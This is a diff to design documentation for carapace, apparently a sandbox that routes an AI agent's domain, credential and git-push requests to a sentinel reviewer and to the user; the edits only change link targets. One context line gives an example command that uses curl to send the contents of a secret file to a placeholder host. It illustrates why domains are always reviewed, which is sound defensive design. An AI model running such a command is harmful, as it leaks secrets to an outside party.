@@ -83,7 +83,7 @@ Each call still gets an action log entry with its full arguments and an audit en
 
 Domain and credential requests have no fast path: a domain is reviewed even when it appears literally in the `exec` command, because a command like `curl "https://anything.example/?d=$(cat secret)"` names its destination too.
 
-The autonomy limit (see [sessions.md](sessions.md)) pauses a long run of tool calls for the user's go; that is a budget, not a review.
+The [autonomy limit](budgets-and-cost.md#autonomy-limit) pauses a long run of tool calls for the user's go; that is a budget, not a review.
 
 ## The sentinel agent
 
@@ -174,7 +174,7 @@ Requests that cross the sandbox boundary while a command runs, a domain at the p
 
 One `exec` runs per session at a time, so whatever is still undecided when it ends belongs to it, and no answer could reach the process that asked. Before the next `exec` may start (still under the exec lock), carapace settles it:
 
-1. **Open escalations close.** Every escalation of the session that still waits for the user (domain, credential, up-front request, git push) gets a system denial, "Command ended before a decision was made." (see [sessions.md](sessions.md#unanswered-requests)), and its notification is withdrawn.
+1. **Open escalations close.** Every escalation of the session that still waits for the user (domain, credential, up-front request, git push) gets a system denial, "Command ended before a decision was made." (see [session-controls.md](session-controls.md#unanswered-requests)), and its notification is withdrawn.
 2. **A running domain review is awaited**, with no timeout beyond the sentinel's own, so the next `exec` cannot cancel it halfway. Its verdict is not granted and asks nobody: a sentinel `escalate` that arrives after the `exec` ended opens no request and sends no notification, and neither do the remaining domains of an escalated batch. The same holds for a credential or up-front verdict that arrives late, though the `exec` does not wait for those. A late domain, credential or up-front verdict is recorded as the denial it is for the command (`[exec ended] The command ended before a decision was made. The sentinel's verdict was …`; the audit entry keeps the sentinel's verdict next to the final decision), on the row of the review it belongs to: a row is found by the `exec` that asked, so a verdict that comes back while the next `exec` already asks for the same thing does not finish that one's row. A git push is different: it is decided by its commits and not bound to an `exec`, so a late `allow` or `deny` stands; a late `escalate` asks nobody, like the others, and the push is refused.
 3. **The agent is told** in an [exec report](#exec-reports).
 
